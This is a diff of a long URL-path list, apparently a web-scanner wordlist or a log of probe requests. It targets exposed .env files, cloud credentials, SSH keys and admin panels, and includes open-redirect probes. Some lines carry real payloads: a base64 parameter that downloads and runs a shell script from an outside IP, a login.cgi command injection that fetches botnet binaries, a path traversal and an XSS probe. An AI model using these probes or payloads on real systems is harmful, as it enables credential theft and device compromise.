@@ -139,6 +139,7 @@ base/.env
 env-config.js
 env.json
 info/
+login
 phpinfo/
 uploads/.env
 .env.example.php
@@ -154,7 +155,6 @@ config.dev.php
 config/.env.php
 configuration.json
 library/.env
-login
 mcp/
 sendgrid/.env.php
 test/.env.php
@@ -615,6 +615,7 @@ wp-login.php
 .gitignore
 RDWeb/Pages/
 _static/.env
+api/v1/version
 config
 database.php
 deployment.yaml
@@ -622,6 +623,7 @@ env/.env
 ext-js/app/common/zld_product_spec.js
 gcp-credentials.json
 graphql
+redfish/v1/
 releases/.env
 wp-config.php.txt
 .env.gz
@@ -634,7 +636,6 @@ admin/login
 airflow.cfg
 ansible.cfg
 api/settings
-api/v1/version
 backend/.git/config
 cgi-bin/welcome
 cgi-mod/index.cgi
@@ -642,7 +643,6 @@ deployment-config.json
 index.php?columns=id%2Cname&ctrl=frontentityselect&entity=list&join=none&offset=0&option=com_acym&perCalls=1&task=loadEntityFront
 infophp.php
 panel/.env
-redfish/v1/
 root/.aws/credentials
 sonicui/7/login/
 webui
@@ -694,6 +694,7 @@ WebInterface/login.html
 admin_login.html
 ads.txt
 api/.env.staging
+api/config
 api/config.php
 api/metrics/run
 api/sonicos/auth
@@ -760,13 +761,15 @@ webui/
 wp-admin/
 .c9/metadata/environment/.env
 .env_example
+?redirect=http://testdomain.com
+?url=http://testdomain.com
 Pipfile.lock
 admin/.env.production
 admin/modules/framework/amp_conf/htdocs/admin/config.php
 administrator/
-api/config
 app/etc/local.xml
 application.yaml
+auth?url=http://testdomain.com
 backup.bak
 backup.sql.gz
 backup.tgz
@@ -782,11 +785,22 @@ debug/vars
 favicon.png
 forgot-password
 frontend/.git/config
+go?url=http://testdomain.com
 index.htm
 install.php
 login.php
 main.js
 next.config.js
+next?next=http://testdomain.com
+out.php?url=http://testdomain.com
+r?url=http://testdomain.com
+redirect-to?url=http://testdomain.com
+redirect.php?goto=http://testdomain.com
+redirect.php?u=http://testdomain.com
+redirect.php?url=http://testdomain.com
+redirect///testdomain.com
+redirect/?url=http://testdomain.com
+redirect?url=http://testdomain.com
 redmine/.env
 serverless.yaml
 serverless.yml
@@ -798,6 +812,7 @@ studioserver/.git/config
 swagger-ui.html
 tests/.env
 tools/.env
+url?url=//testdomain.com
 web/.git/config
 wiki
 wordpress/.env
@@ -821,8 +836,6 @@ www.tar.gz
 .env.vault
 .gitconfig
 .pgpass
-?redirect=http://testdomain.com
-?url=http://testdomain.com
 RDWeb/Pages/en-US/login.aspx
 actuator
 admin-app/.env
@@ -830,8 +843,8 @@ admin.php
 admin/modules/framework/amp_conf/var/www/html/admin/config.php
 api-docs
 api/config.env
+api/health
 app/.env.example
-auth?url=http://testdomain.com
 aws.json
 awstats/.env
 blog/wp-login.php
@@ -851,7 +864,6 @@ en/.env
 engine/.env
 exapi/.env
 functions/.env
-go?url=http://testdomain.com
 goform/setUsbUnload
 horizon
 id_dsa
@@ -865,29 +877,19 @@ license.txt
 master/.env
 modules/faxnew/lang/
 new/.env.production
-next?next=http://testdomain.com
-out.php?url=http://testdomain.com
 password/reset
 phpmyadmin/config.inc.php
 pi.php
 pom.xml
+por/login_psw.csp
 private.key
 psnlink/.env
 public/.env.local
 public/.env.production
 public/.env.staging
-r?url=http://testdomain.com
-redirect-to?url=http://testdomain.com
-redirect.php?goto=http://testdomain.com
-redirect.php?u=http://testdomain.com
-redirect.php?url=http://testdomain.com
-redirect///testdomain.com
-redirect/?url=http://testdomain.com
-redirect?url=http://testdomain.com
 root/.aws/config
 script/.env
 swagger/v1/swagger.json
-url?url=//testdomain.com
 var/www/html/.env
 website/.env
 wordpress/wp-login.php
@@ -903,7 +905,6 @@ __tests__/test-become/.env
 admin/info.php
 admin/login/livewire/update
 ai/site-profile.json
-api/health
 app
 auth/register
 authorized_keys
@@ -937,6 +938,7 @@ images/
 images/transparentpix.gif
 index.jsp
 infra/.env
+kylin/
 language/en-GB/en-GB.xml
 llms.txt
 local.settings.json
@@ -948,7 +950,6 @@ onboarding
 openapi.yaml
 p/login/
 phpversion.php
-por/login_psw.csp
 register/livewire/update
 resources/.env
 rest/.env
@@ -1086,6 +1087,7 @@ geoserver/web/wicket/bookmarkable/org.geoserver.web.AboutGeoServerPage
 gradle.properties
 gunicorn.conf.py
 home.tar.gz
+html/index.html
 human.aspx?arg12=infotech
 id_ed25519
 id_rsa.pub
@@ -1095,7 +1097,6 @@ index.plx?app=eup
 info.asp
 ise/img/rm-logo_small.png
 k8s/.env
-kylin/
 laravel/.env.local
 laravel/.env.production
 laravel/.env.staging
@@ -1263,7 +1264,6 @@ gemini.env
 git/.env
 gitlab-ci.yml
 html/.git/config
-html/index.html
 identity
 identity/jsLibs/IdmBrandingBar.js
 index.js
@@ -1961,6 +1961,7 @@ MyAdmin/index.php?lang=en
 PMA/index.php?lang=en
 Pipfile
 Socketio/.env
+System/Ping
 Travel_form/.env
 __/firebase/init.json
 __phpmyadmin/index.php?lang=en
@@ -3423,7 +3424,6 @@ StAgInG/.EnV
 Stag/.env
 Stage/.env
 Staging/.env
-System/Ping
 Tests/Application/.env
 Theme/.env
 Trace.axd
@@ -4128,6 +4128,7 @@ app/etc/env.php.bak
 app/etc/local.xml.additional
 app/frontend/.env.example
 app/google-services.json
+app/login
 app/options.py
 app/production.db
 app/production.sqlite
@@ -5112,6 +5113,7 @@ erp/.env.dist
 erp/.env.jpg
 erp/.env.local
 erp/config.env
+error
 error.env
 error.txt
 error/error.log
@@ -5479,6 +5481,7 @@ index.js.map
 index.php.old
 index.php/management/set_timezone
 index.php/monitor/operations/utilities/
+index.php?c=index&a=login
 index.php?file=../../../../../../var/www/html/.env
 index.php?option=com_jce
 index.php?option=com_pagebuilderck
@@ -5744,6 +5747,7 @@ log/warn.log
 log4j.properties
 log_visitor/.env
 login/Auth
+login/requireLogin
 login/sendgrid.env
 login?pp=enable&pp=env
 logistics/.env
@@ -5970,6 +5974,8 @@ oauth/v2/api-docs
 objectif-750/.env
 objects/getImageMP4.php?base64Url=Y2QgL3RtcDtybSAtcmYgd2dldC5zaDt3Z2V0IGh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7Y3VybCAtTyBodHRwOi8vNjQuMTg4LjkxLjE4OC93Z2V0LnNoO3NoIHdnZXQuc2ggYXZ2aWRlbw&format=jpg
 objects/getSpiritsFromVideo.php?base64Url=Y2QgL3RtcDtybSAtcmYgd2dldC5zaDt3Z2V0IGh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7Y3VybCAtTyBodHRwOi8vNjQuMTg4LjkxLjE4OC93Z2V0LnNoO3NoIHdnZXQuc2ggYXZ2aWRlbw&format=jpg
+ocpp
+ocpp/
 october/.env
 octobercms/.env
 octuput/.env
@@ -6313,6 +6319,7 @@ react_app/.env.development
 react_todo/.env
 reactjs/.env
 recentservers.xml
+redfish/v1
 redmine/config/configuration.yml
 redmine/config/environment.rb
 redmine/config/initializers/secret_token.rb
@@ -6953,6 +6960,8 @@ tools/phpinfo.php
 topbrand/.env
 topup/.env
 tox.ini
+tplus/
+tplus/view/login.html
 tps/.env
 trace/.env
 tracking/.env
@@ -8151,6 +8160,7 @@ RNyC
 RPC2
 RSC/R/0u0h8k9qqz6q4wr.txt
 RSC/cbu8y1xolsftybm.txt
+SMS_MP/.sms_aut?MPLIST
 SiteLoader
 WEB-INF/classes/application.properties?v=18e6211ce2d00e2b
 WEB-INF/classes/application.yml?v=18e6211ceaff9814
@@ -8481,7 +8491,6 @@ app/etc/config.php
 app/http/.env
 app/jobs/.env
 app/konfig/.env
-app/login
 app/logs/prod.log
 app/mail/.env
 app/notifications/.env
@@ -9118,7 +9127,6 @@ enventa/.env
 environment.js
 environment.yml
 environments/test/.env
-error
 error.log?v=18e6211e0907b2fd
 error/
 es/_cluster/health
@@ -9271,7 +9279,6 @@ index.php/admin
 index.php/admin/login
 index.php/ajax/
 index.php/login
-index.php?c=index&a=login
 index.php?p=admin/actions/assets/generate-transform
 index.php?p=admin/dashboard
 index.php?q=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
@@ -9329,6 +9336,7 @@ js
 js/.env?v=18e62112771f0f12
 js/main.js?v=18e6211124d895fa
 jsonpath
+jsonrpc
 jtumi5n2rz3ze3
 ju9t0fhp8tatgc
 jupyter_server_config.json?v=18e6211e730101e6
@@ -9389,6 +9397,7 @@ kyc/.env.dist
 kyc/.env.prod
 kyc/.env.save
 kyc/.env?v=18e62111a3fcfdc6
+kylin/api/user/authentication
 lambda/.env?v=18e6211f7dcdfb73
 lara/info.php?v=18e6211ccc7d897d
 lara/phpinfo.php?v=18e6211ccc93abfd
@@ -9446,7 +9455,6 @@ log.tar.gz
 log/app.log?v=18e6211e01dbad22
 login.cgi?cli=aa%20aa%27;cd%20/tmp;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mips%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mpsl%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm7%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%27$
 login/%252eenv
-login/requireLogin
 logs
 logs.tar.gz
 logs/.env.error
@@ -9620,8 +9628,6 @@ nxb4snkj7aw1l0
 nyb0h0bwth696x
 oaiq3pm3pcm0ge
 oauth/authorize
-ocpp
-ocpp/
 odinhttpcall1793377655
 odinhttpcall1793377692
 odinhttpcall1793411933
@@ -9833,7 +9839,6 @@ readme_files/.env
 reconx-646de297d382
 reconx-cf19e009375d
 recordings/
-redfish/v1
 redis
 redis/.env
 redis/info
@@ -10035,6 +10040,7 @@ sparkpost.env
 spinnaker/.env.canary
 spring.zip
 sql/backup.sql.gz
+sqoop/version
 src
 src/
 src/.env?v=18e6211f35e41269
@@ -10219,8 +10225,6 @@ token
 token/.env?v=H6c3c
 tools/%2eenv?v=SG4o1
 tools/.env?v=SG4o1
-tplus/
-tplus/view/login.html
 trace.axd
 tracking/%2eenv?v=HFIgy
 translate_a/single?client=gtx&sl=en&tl=zh-CN&dt=t&q=test
